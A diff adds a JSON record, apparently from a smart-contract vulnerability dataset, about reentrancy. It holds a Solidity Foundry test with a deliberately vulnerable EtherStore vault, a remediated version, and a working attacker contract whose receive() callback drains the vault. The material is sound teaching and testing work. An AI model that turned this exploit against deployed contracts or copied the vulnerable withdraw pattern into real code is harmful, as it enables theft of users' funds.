@@ -1,0 +1,28 @@
+{
+  "id": "defivuln_reentrancy",
+  "slug": "reentrancy_swc107reentranc",
+  "vuln_type": "SWC-107-Reentrancy",
+  "protocol_name": "Reentrancy",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [
+    "reentrancy"
+  ],
+  "aliases": [],
+  "description": "The EtherStore Reentrancy Vulnerability is a flaw in the smart contract design that allows an attacker to exploit reentrancy and withdraw more funds than they are entitled to from the EtherStore contract. The vulnerability arises due to the withdrawFunds function in the EtherStore contract, where the Ether is transferred to the attacker's address before updating their balance. This allows the attacker's contract to make a reentrant call back to the withdrawFunds function before the balance updat",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\n\n/*\nName: Reentrancy Vulnerability\n\nDescription:\nThe EtherStore Reentrancy Vulnerability is a flaw in the smart contract design that allows \nan attacker to exploit reentrancy and withdraw more funds than they are entitled to from the EtherStore contract. \nThe vulnerability arises due to the withdrawFunds function in the EtherStore contract,\nwhere the Ether is transferred to the attacker's address before updating their balance. \nThis allows the attacker's contract to make a reentrant call back to the withdrawFunds function before the balance update, \nleading to multiple withdrawals and potentially draining all the Ether from the EtherStore contract.\n\nScenario:\nEtherStore is a simple vault, it can manage everyone's ethers.\nBut it's vulnerable, can you steal all the ethers ?\n\nMitigation:\nFollow check-effect-interaction and use OpenZeppelin Reentrancy Guard.\n\nREF\nhttps://slowmist.medium.com/introduction-to-smart-contract-vulnerabilities-reentrancy-attack-2893ec8390a\nhttps://consensys.github.io/smart-contract-best-practices/attacks/reentrancy/\n\n*/\n\ncontract EtherStore {\n    mapping(address => uint256) public balances;\n\n    function deposit() public payable {\n        balances[msg.sender] += msg.value;\n    }\n\n    function withdrawFunds(uint256 _weiToWithdraw) public {\n        require(balances[msg.sender] >= _weiToWithdraw);\n        (bool send, ) = msg.sender.call{value: _weiToWithdraw}(\"\");\n        require(send, \"send failed\");\n\n        // check if after send still enough to avoid underflow\n        if (balances[msg.sender] >= _weiToWithdraw) {\n            balances[msg.sender] -= _weiToWithdraw;\n        }\n    }\n}\n\ncontract EtherStoreRemediated {\n    mapping(address => uint256) public balances;\n    bool internal locked;\n\n    modifier nonReentrant() {\n        require(!locked, \"No re-entrancy\");\n        locked = true;\n        _;\n        locked = false;\n    }\n\n    function deposit() public payable {\n        balances[msg.sender] += msg.value;\n    }\n\n    function withdrawFunds(uint256 _weiToWithdraw) public nonReentrant {\n        require(balances[msg.sender] >= _weiToWithdraw);\n        balances[msg.sender] -= _weiToWithdraw;\n        (bool send, ) = msg.sender.call{value: _weiToWithdraw}(\"\");\n        require(send, \"send failed\");\n    }\n}\n\ncontract ContractTest is Test {\n    EtherStore store;\n    EtherStoreRemediated storeRemediated;\n    EtherStoreAttack attack;\n    EtherStoreAttack attackRemediated;\n\n    function setUp() public {\n        store = new EtherStore();\n        storeRemediated = new EtherStoreRemediated();\n        attack = new EtherStoreAttack(address(store));\n        attackRemediated = new EtherStoreAttack(address(storeRemediated));\n        vm.deal(address(store), 5 ether);\n        vm.deal(address(storeRemediated), 5 ether);\n        vm.deal(address(attack), 2 ether);\n        vm.deal(address(attackRemediated), 2 ether);\n    }\n\n    function testReentrancy() public {\n        attack.Attack();\n    }\n\n    function test_RevertRemediated() public {\n        attackRemediated.Attack();\n    }\n}\n\ncontract EtherStoreAttack is Test {\n    EtherStore store;\n\n    constructor(address _store) {\n        store = EtherStore(_store);\n    }\n\n    function Attack() public {\n        console.log(\"EtherStore balance\", address(store).balance);\n\n        store.deposit{value: 1 ether}();\n\n        console.log(\n            \"Deposited 1 Ether, EtherStore balance\",\n            address(store).balance\n        );\n        store.withdrawFunds(1 ether); // exploit here\n\n        console.log(\"Attack contract balance\", address(this).balance);\n        console.log(\"EtherStore balance\", address(store).balance);\n    }\n\n    // fallback() external payable {}\n\n    // we want to use fallback function to exploit reentrancy\n    receive() external payable {\n        console.log(\"Attack contract balance\", address(this).balance);\n        console.log(\"EtherStore balance\", address(store).balance);\n        if (address(store).balance >= 1 ether) {\n            store.withdrawFunds(1 ether); // exploit here\n        }\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/Reentrancy.sol",
+    "mitigation": "Follow check-effect-interaction and use OpenZeppelin Reentrancy Guard.",
+    "references": [
+      "https://slowmist.medium.com/introduction-to-smart-contract-vulnerabilities-reentrancy-attack-2893ec8390a",
+      "https://consensys.github.io/smart-contract-best-practices/attacks/reentrancy/"
+    ]
+  }
+}
